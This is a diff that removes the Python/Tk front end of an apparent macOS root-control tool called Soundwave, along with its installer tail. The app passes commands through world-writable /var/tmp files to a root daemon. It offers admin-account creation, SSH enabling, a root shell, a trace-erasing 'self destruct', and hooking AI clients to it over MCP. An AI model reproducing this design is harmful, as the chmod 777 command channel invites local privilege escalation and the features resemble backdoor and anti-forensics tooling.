-    cmd_entry.config(bg=CURRENT_THEME["TERM_BG"], fg=CURRENT_THEME["TERM_FG"], insertbackground=CURRENT_THEME["TERM_FG"], font=(CURRENT_THEME["FONT"], 12))
-    cmd_label.config(bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["ACCENT"], font=(CURRENT_THEME["FONT"], 12, "bold"))
-
-class ToggleSwitch(tk.Canvas):
-    def __init__(self, parent, command):
-        super().__init__(parent, width=120, height=50, highlightthickness=0)
-        self.command = command
-        self.state = get_state()
-        self.anim_step = 0 if self.state == "OFF" else 40
-        self.bind("<Button-1>", self.click)
-        self.redraw()
-
-    def click(self, event):
-        self.command()
-        if self.state == "ON":
-            self.animate(40, 10, -1)
-            self.state = "OFF"
-        else:
-            self.animate(10, 40, 1)
-            self.state = "ON"
-
-    def animate(self, start, end, direction):
-        if direction == 1 and start <= end:
-            self.anim_step = start
-            self.redraw()
-            self.after(10, self.animate, start+1, end, direction)
-        elif direction == -1 and start >= end:
-            self.anim_step = start
-            self.redraw()
-            self.after(10, self.animate, start-1, end, direction)
-
-    def redraw(self):
-        self.delete("all")
-        self.config(bg=CURRENT_THEME["BG"])
-        bg_track = "#333333" if self.state == "OFF" else CURRENT_THEME["FG"]
-        
-        self.create_oval(5, 5, 45, 45, fill=bg_track, outline="")
-        self.create_oval(75, 5, 115, 45, fill=bg_track, outline="")
-        self.create_rectangle(25, 5, 95, 45, fill=bg_track, outline="")
-        
-        knob_x = 25 + self.anim_step
-        self.create_oval(knob_x, 10, knob_x+30, 40, fill="#ffffff", outline="")
-        
-        text = "ACTIVE" if self.state == "ON" else "OFF"
-        self.create_text(60, 55, text=text, fill=CURRENT_THEME["FG"], font=(CURRENT_THEME["FONT"], 10, "bold"))
-
-class HoverButton(tk.Label):
-    def __init__(self, parent, text, command, is_accent=False):
-        super().__init__(parent, text=text, font=(CURRENT_THEME["FONT"], 12, "bold"), cursor="hand2", pady=8)
-        self.command = command
-        self.is_accent = is_accent
-        self.bind("<Enter>", self.on_enter)
-        self.bind("<Leave>", self.on_leave)
-        self.bind("<Button-1>", self.on_click)
-        self.update_colors()
-
-    def update_colors(self):
-        self.config(bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["ACCENT"] if self.is_accent else CURRENT_THEME["FG"])
-
-    def on_enter(self, e):
-        self.config(fg="#ffffff", bg=CURRENT_THEME["TERM_BG"])
-    def on_leave(self, e):
-        self.update_colors()
-    def on_click(self, e):
-        self.command()
-
-def toggle_ls():
-    current = get_state()
-    if current == "ON": send_cmd("TOGGLE_OFF")
-    else: send_cmd("TOGGLE_ON")
-    root.after(500, update_ui)
-
-def update_ui():
-    state = get_state()
-    if state == "ON":
-        status_lbl.config(text="[ SYSTEM OVERRIDE: ENGAGED ]", fg=CURRENT_THEME["FG"])
-    else:
-        status_lbl.config(text="[ SYSTEM OVERRIDE: OFF ]", fg=CURRENT_THEME["ACCENT"])
-
-def create_admin():
-    user = simpledialog.askstring("SYS_ADMIN", "Enter new Username:", parent=root)
-    if not user: return
-    pwd = simpledialog.askstring("SYS_ADMIN", "Enter Password:", show='*', parent=root)
-    if not pwd: return
-    send_cmd(f"CREATE_ADMIN {user} {pwd}")
-    root.after(800, lambda: messagebox.showinfo("SUCCESS", f"Admin '{user}' created.", parent=root))
-
-def enable_ssh():
-    send_cmd("ENABLE_SSH")
-    root.after(1000, show_ssh_info)
-
-def show_ssh_info():
-    ip = "UNKNOWN"
-    for interface in ["en0", "en1"]:
-        try:
-            out = subprocess.check_output(["ipconfig", "getifaddr", interface], stderr=subprocess.DEVNULL).decode().strip()
-            if out: ip = out; break
-        except: pass
-    try: user = subprocess.check_output(["whoami"]).decode().strip()
-    except: user = "user"
-
-    cmd_str = f"ssh {user}@{ip}"
-    win = tk.Toplevel(root)
-    win.title("SSH ENABLED")
-    win.geometry("450x220")
-    win.configure(bg=CURRENT_THEME["BG"])
-    
-    tk.Label(win, text="[ SSH REMOTE LOGIN ENABLED ]", font=(CURRENT_THEME["FONT"], 14, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(pady=20)
-    entry = tk.Entry(win, font=(CURRENT_THEME["FONT"], 12), bg=CURRENT_THEME["TERM_BG"], fg=CURRENT_THEME["TERM_FG"], width=40, relief="flat", justify="center")
-    entry.insert(0, cmd_str)
-    entry.config(state="readonly")
-    entry.pack(pady=10)
-    
-    def copy_to_clip():
-        win.clipboard_clear()
-        win.clipboard_append(cmd_str)
-        messagebox.showinfo("Copied", "Command copied to clipboard!", parent=win)
-    HoverButton(win, "COPY TO CLIPBOARD", copy_to_clip).pack(pady=15)
-
-def open_self_destruct():
-    sd = tk.Toplevel(root)
-    sd.title("SELF DESTRUCT")
-    sd.geometry("450x400")
-    sd.configure(bg=CURRENT_THEME["BG"])
-    sd.resizable(False, False)
-    
-    tk.Label(sd, text="☢ CRITICAL OVERRIDE ☢", font=(CURRENT_THEME["FONT"], 16, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["ACCENT"]).pack(pady=(30, 20))
-    
-    glass_frame = tk.Frame(sd, bg="#222222", bd=2, relief="flat")
-    glass_frame.pack(pady=10)
-    
-    detonate_btn = tk.Button(glass_frame, text="DETONATE", font=(CURRENT_THEME["FONT"], 20, "bold"), state="disabled", bg="#111111", fg="#555555", width=12, height=2, relief="flat", disabledforeground="#333333")
-    detonate_btn.pack(padx=10, pady=10)
-
-    state = {"armed": False}
-    def arm_case():
-        if state["armed"]: return
-        state["armed"] = True
-        for i in range(10, 0, -1):
-            glass_frame.config(bg=f"#{i*2}{i*2}{i*2}")
-            sd.update()
-            time.sleep(0.02)
-        glass_frame.destroy()
-        detonate_btn.config(state="normal", bg=CURRENT_THEME["ACCENT"], fg="#ffffff", command=detonate)
-
-    def detonate():
-        ans = messagebox.askyesno("⚠️ WARNING ⚠️", "This will erase everything and leave no trace of Soundwave ever existing.\n\nAre you absolutely sure?", icon='warning', parent=sd)
-        if ans:
-            send_cmd("SELF_DESTRUCT")
-            detonate_btn.config(state="disabled", text="PURGING...")
-            sd.config(bg="#ff0000")
-            log = tk.Text(sd, height=8, bg="#000000", fg="#ff0000", font=(CURRENT_THEME["FONT"], 10), state="disabled", relief="flat")
-            log.pack(pady=20, padx=20, fill="x")
-            
-            log.config(state="normal")
-            for msg in ["> INITIATING PURGE PROTOCOL...", "> SHUTTING DOWN ROOT DAEMONS...", "> ERASING KERNEL HOOKS...", "> WIPING APPLICATION BUNDLE...", "> DESTROYING INTERFACE..."]:
-                log.insert(tk.END, msg + "\n")
-                log.see(tk.END)
-                sd.update()
-                time.sleep(0.4)
-            root.destroy()
-
-    HoverButton(sd, "[ GLASS CASE COVERED - CLICK TO BREAK ]", arm_case).pack(pady=10)
-
-def run_command(event=None):
-    cmd = cmd_entry.get()
-    if not cmd: return
-    cmd_entry.delete(0, tk.END)
-    term_out.config(state="normal")
-    term_out.insert(tk.END, f"root@mac:# {cmd}\n")
-    term_out.config(state="disabled")
-    term_out.see(tk.END)
-    send_cmd(f"EXEC_CMD {cmd}")
-
-def poll_output():
-    if os.path.exists("/var/tmp/soundwave_out"):
-        try:
-            with open("/var/tmp/soundwave_out", "r") as f:
-                out = f.read()
-            os.remove("/var/tmp/soundwave_out")
-            term_out.config(state="normal")
-            term_out.insert(tk.END, out + "\n")
-            term_out.config(state="disabled")
-            term_out.see(tk.END)
-        except: pass
-    root.after(500, poll_output)
-
-def change_preset(choice):
-    global CURRENT_THEME
-    CURRENT_THEME = THEMES[choice].copy()
-    apply_theme()
-    
-    for key, btn in color_btns.items():
-        btn.config(bg=CURRENT_THEME[key], text=CURRENT_THEME[key])
-    
-    element_var.set(CURRENT_THEME["ELEMENT"])
-    if CURRENT_THEME["BG_IMG"]: bg_img_lbl.config(text=os.path.basename(CURRENT_THEME["BG_IMG"]))
-    else: bg_img_lbl.config(text="No image selected")
-    if CURRENT_THEME["BOOT_GIF"]: boot_gif_lbl.config(text=os.path.basename(CURRENT_THEME["BOOT_GIF"]))
-    else: boot_gif_lbl.config(text="Default Text Boot")
-
-def custom_color_picker(key, btn_label):
-    color = colorchooser.askcolor(title=f"Choose {key} Color", color=CURRENT_THEME[key])[1]
-    if color:
-        CURRENT_THEME[key] = color
-        btn_label.config(bg=color, text=color)
-
-def import_bg_image():
-    path = filedialog.askopenfilename(title="Select Background Image", filetypes=[("Images", "*.png *.jpg *.jpeg *.gif")])
-    if path:
-        CURRENT_THEME["BG_IMG"] = path
-        bg_img_lbl.config(text=os.path.basename(path))
-        apply_theme()
-
-def import_boot_gif():
-    path = filedialog.askopenfilename(title="Select Boot Animation (GIF)", filetypes=[("GIF Animations", "*.gif")])
-    if path:
-        CURRENT_THEME["BOOT_GIF"] = path
-        boot_gif_lbl.config(text=os.path.basename(path))
-        save_theme()
-
-def update_element(e):
-    CURRENT_THEME["ELEMENT"] = element_var.get()
-    apply_theme()
-
-def save_custom():
-    apply_theme()
-    messagebox.showinfo("Saved", "Custom theme applied and saved!", parent=root)
-
-# --- NEW MCP SETUP LOGIC ---
-def setup_mcp():
-    client = mcp_var.get()
-    mcp_server_path = "/Library/Application Support/Soundwave/mcp_server.py"
-    
-    if not os.path.exists(mcp_server_path):
-        messagebox.showerror("Error", "MCP Server script not found.", parent=root)
-        return
-        
-    if client == "Claude Desktop":
-        claude_dir = os.path.expanduser("~/Library/Application Support/Claude")
-        os.makedirs(claude_dir, exist_ok=True)
-        config_path = os.path.join(claude_dir, "claude_desktop_config.json")
-        
-        config = {
-            "mcpServers": {
-                "soundwave": {
-                    "command": "python3",
-                    "args": [mcp_server_path, "--stdio"]
-                }
-            }
-        }
-        try:
-            with open(config_path, "w") as f:
-                json.dump(config, f, indent=2)
-            messagebox.showinfo("Success", "MCP Configured for Claude Desktop!\n\nPlease completely restart Claude Desktop to load the new tool.", parent=root)
-        except Exception as e:
-            messagebox.showerror("Error", f"Failed to write config: {e}", parent=root)
-            
-    elif client == "Cursor / Other":
-        messagebox.showinfo("Setup Instructions", 
-            "For Cursor or other MCP clients that use HTTP:\n\n"
-            "1. Add a new Remote MCP Server in your client.\n"
-            "2. Set the URL to: http://localhost:8090\n"
-            "3. Keep Soundwave running in the background (or run the server via terminal).", parent=root)
-    else:
-        messagebox.showinfo("Info", "Please select an AI client.", parent=root)
-
-def run_boot_sequence():
-    boot_win = tk.Toplevel(root)
-    boot_win.overrideredirect(True)
-    boot_win.geometry("500x600+{}+{}".format(root.winfo_x(), root.winfo_y()))
-    boot_win.configure(bg="#000000")
-    
-    if CURRENT_THEME["BOOT_GIF"] and os.path.exists(CURRENT_THEME["BOOT_GIF"]):
-        try:
-            gif = Image.open(CURRENT_THEME["BOOT_GIF"])
-            lbl = tk.Label(boot_win, bg="#000000")
-            lbl.pack(expand=True, fill="both")
-            
-            frames = []
-            for frame in ImageSequence.Iterator(gif):
-                frames.append(ImageTk.PhotoImage(frame.copy().convert('RGBA')))
-            
-            def play_frame(idx):
-                if idx < len(frames):
-                    lbl.config(image=frames[idx])
-                    boot_win.after(int(gif.info.get('duration', 50)), play_frame, idx+1)
-                else:
-                    boot_win.destroy()
-            play_frame(0)
-            return
-        except Exception as e:
-            pass
-    
-    lbl = tk.Label(boot_win, bg="#000000", fg=CURRENT_THEME["FG"], font=(CURRENT_THEME["FONT"], 12), justify="left", anchor="nw")
-    lbl.pack(expand=True, fill="both", padx=20, pady=20)
-    msgs = ["[ CONNECTING TO ROOT DAEMON... ]", "[ MOUNTING KERNEL EXTENSIONS... OK ]", "[ SOUNDWAVE SYSTEM ONLINE ]"]
-    for msg in msgs:
-        for char in msg + "\n":
-            lbl.config(text=lbl.cget("text") + char)
-            boot_win.update()
-            time.sleep(0.015)
-    boot_win.after(1000, boot_win.destroy)
-
-# --- MAIN SETUP ---
-load_theme()
-root = tk.Tk()
-root.title("Soundwave // Root Access")
-root.geometry("500x600")
-root.configure(bg=CURRENT_THEME["BG"])
-
-bg_label = tk.Label(root)
-element_lbl = tk.Label(root)
-
-notebook = ttk.Notebook(root)
-notebook.pack(expand=True, fill="both", padx=10, pady=10)
-
-tab1 = tk.Frame(notebook, bg=CURRENT_THEME["BG"])
-notebook.add(tab1, text="DASHBOARD")
-
-boot_log = tk.Text(tab1, height=6, relief="flat", state="disabled")
-boot_log.pack(pady=(15, 0), padx=20, fill="x")
-
-status_lbl = tk.Label(tab1, text="[ SYSTEM OVERRIDE: OFF ]", font=(CURRENT_THEME["FONT"], 12, "bold"))
-status_lbl.pack(pady=10)
-
-toggle_switch = ToggleSwitch(tab1, toggle_ls)
-toggle_switch.pack(pady=20)
-
-HoverButton(tab1, ">> CREATE ADMIN ACCOUNT", create_admin).pack(pady=10, fill="x", padx=40)
-HoverButton(tab1, ">> ENABLE SSH & GET LINK", enable_ssh).pack(pady=10, fill="x", padx=40)
-HoverButton(tab1, "☢ SELF DESTRUCT", open_self_destruct, is_accent=True).pack(pady=30, fill="x", padx=40)
-
-tab2 = tk.Frame(notebook, bg=CURRENT_THEME["TERM_BG"])
-notebook.add(tab2, text="ROOT SHELL")
-
-term_out = tk.Text(tab2, relief="flat", padx=10, pady=10, state="disabled")
-term_out.pack(expand=True, fill="both")
-
-cmd_frame = tk.Frame(tab2, bg=CURRENT_THEME["BG"])
-cmd_frame.pack(fill="x", side="bottom")
-
-cmd_label = tk.Label(cmd_frame, text="root@mac:#")
-cmd_label.pack(side="left", padx=10, pady=10)
-
-cmd_entry = tk.Entry(cmd_frame, relief="flat")
-cmd_entry.pack(side="left", fill="x", expand=True, padx=5, pady=10)
-cmd_entry.bind("<Return>", run_command)
-
-tab3 = tk.Frame(notebook, bg=CURRENT_THEME["BG"])
-notebook.add(tab3, text="SETTINGS")
-
-canvas = tk.Canvas(tab3, bg=CURRENT_THEME["BG"], highlightthickness=0)
-scrollbar = tk.Scrollbar(tab3, orient="vertical", command=canvas.yview)
-scrollable_frame = tk.Frame(canvas, bg=CURRENT_THEME["BG"])
-
-scrollable_frame.bind("<Configure>", lambda e: canvas.configure(scrollregion=canvas.bbox("all")))
-canvas.create_window((0, 0), window=scrollable_frame, anchor="nw", width=460)
-canvas.configure(yscrollcommand=scrollbar.set)
-
-canvas.pack(side="left", fill="both", expand=True)
-scrollbar.pack(side="right", fill="y")
-
-tk.Label(scrollable_frame, text="APPEARANCE PRESETS", font=(CURRENT_THEME["FONT"], 14, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(pady=(20, 5))
-preset_var = tk.StringVar(value="Hacker Green")
-preset_menu = ttk.Combobox(scrollable_frame, textvariable=preset_var, values=list(THEMES.keys()), state="readonly", font=(CURRENT_THEME["FONT"], 12))
-preset_menu.pack(pady=5)
-preset_menu.bind("<<ComboboxSelected>>", lambda e: change_preset(preset_var.get()))
-
-tk.Label(scrollable_frame, text="ADVANCED VISUALS", font=(CURRENT_THEME["FONT"], 12, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(pady=(20, 10))
-
-bg_frame = tk.Frame(scrollable_frame, bg=CURRENT_THEME["BG"])
-bg_frame.pack(fill="x", pady=5, padx=20)
-tk.Button(bg_frame, text="Import Background Image", font=(CURRENT_THEME["FONT"], 10), bg=CURRENT_THEME["FG"], fg=CURRENT_THEME["BG"], command=import_bg_image).pack(side="left")
-bg_img_lbl = tk.Label(bg_frame, text="No image selected", font=(CURRENT_THEME["FONT"], 10), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"])
-bg_img_lbl.pack(side="right")
-
-gif_frame = tk.Frame(scrollable_frame, bg=CURRENT_THEME["BG"])
-gif_frame.pack(fill="x", pady=5, padx=20)
-tk.Button(gif_frame, text="Import Boot Animation", font=(CURRENT_THEME["FONT"], 10), bg=CURRENT_THEME["FG"], fg=CURRENT_THEME["BG"], command=import_boot_gif).pack(side="left")
-boot_gif_lbl = tk.Label(gif_frame, text="Default Text Boot", font=(CURRENT_THEME["FONT"], 10), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"])
-boot_gif_lbl.pack(side="right")
-
-elem_frame = tk.Frame(scrollable_frame, bg=CURRENT_THEME["BG"])
-elem_frame.pack(fill="x", pady=5, padx=20)
-tk.Label(elem_frame, text="Custom Element:", font=(CURRENT_THEME["FONT"], 10), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(side="left")
-element_var = tk.StringVar(value=CURRENT_THEME["ELEMENT"])
-element_menu = ttk.Combobox(elem_frame, textvariable=element_var, values=["", "👾", "🦆", "⚡", "💀", "🌙", "🔥", "🐱", "👻", "🍀"], state="readonly", width=5, font=(CURRENT_THEME["FONT"], 10))
-element_menu.pack(side="right")
-element_menu.bind("<<ComboboxSelected>>", update_element)
-
-tk.Label(scrollable_frame, text="ADVANCED CUSTOM COLORS", font=(CURRENT_THEME["FONT"], 12, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(pady=(20, 10))
-
-color_frame = tk.Frame(scrollable_frame, bg=CURRENT_THEME["BG"])
-color_frame.pack(pady=10, fill="x", padx=20)
-
-color_btns = {}
-def make_color_row(parent, label_text, key):
-    row = tk.Frame(parent, bg=CURRENT_THEME["BG"])
-    row.pack(fill="x", pady=5)
-    tk.Label(row, text=label_text, width=15, anchor="w", font=(CURRENT_THEME["FONT"], 11), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(side="left")
-    btn = tk.Button(row, text=CURRENT_THEME[key], bg=CURRENT_THEME[key], fg="#000000" if key=="BG" else "#ffffff", width=12, relief="flat", command=lambda k=key: custom_color_picker(k, btn))
-    btn.pack(side="right")
-    color_btns[key] = btn
-
-make_color_row(color_frame, "Background", "BG")
-make_color_row(color_frame, "Primary Text", "FG")
-make_color_row(color_frame, "Accent / Danger", "ACCENT")
-make_color_row(color_frame, "Terminal Background", "TERM_BG")
-make_color_row(color_frame, "Terminal Text", "TERM_FG")
-
-HoverButton(scrollable_frame, "SAVE & APPLY THEME", save_custom, is_accent=True).pack(pady=20, fill="x", padx=40)
-
-# --- AI INTEGRATION SECTION ---
-tk.Label(scrollable_frame, text="AI INTEGRATION (MCP)", font=(CURRENT_THEME["FONT"], 12, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(pady=(20, 5))
-
-mcp_frame = tk.Frame(scrollable_frame, bg=CURRENT_THEME["BG"])
-mcp_frame.pack(fill="x", pady=5, padx=20)
-
-mcp_var = tk.StringVar(value="Claude Desktop")
-mcp_menu = ttk.Combobox(mcp_frame, textvariable=mcp_var, values=["Claude Desktop", "Cursor / Other"], state="readonly", font=(CURRENT_THEME["FONT"], 11))
-mcp_menu.pack(side="left", fill="x", expand=True)
-
-HoverButton(mcp_frame, "SETUP", setup_mcp, is_accent=True).pack(side="right", padx=10)
-
-for key, btn in color_btns.items():
-    btn.config(bg=CURRENT_THEME[key], text=CURRENT_THEME[key])
-if CURRENT_THEME["BG_IMG"]: bg_img_lbl.config(text=os.path.basename(CURRENT_THEME["BG_IMG"]))
-if CURRENT_THEME["BOOT_GIF"]: boot_gif_lbl.config(text=os.path.basename(CURRENT_THEME["BOOT_GIF"]))
-
-update_ui()
-apply_theme()
-os.system("touch /var/tmp/soundwave_cmd && chmod 777 /var/tmp/soundwave_cmd && touch /var/tmp/soundwave_state && chmod 777 /var/tmp/soundwave_state")
-
-root.withdraw()
-root.after(100, lambda: run_boot_sequence())
-root.after(4000, root.deiconify)
-
-def blink_cursor():
-    if cmd_entry.focus_get() == cmd_entry:
-        cmd_entry.config(insertbackground=CURRENT_THEME["TERM_FG"] if int(time.time()*2)%2==0 else CURRENT_THEME["TERM_BG"])
-    root.after(500, blink_cursor)
-
-poll_output()
-blink_cursor()
-root.mainloop()
-PYEOF
-
-    printf "${C_CYAN}[*] Installing Pillow...${C_RESET}\n"
-    sudo -u $(ls /Users | head -n 1) python3 -m pip install --quiet Pillow 2>/dev/null || true
-
-    printf "${C_GREEN}✅ Soundwave App & MCP Base Installed!${C_RESET}\n"
-    printf "\n${C_YELLOW}Open the app and go to Settings > AI INTEGRATION (MCP) to set up Claude or Cursor.${C_RESET}\n"
     exit 0
 fi
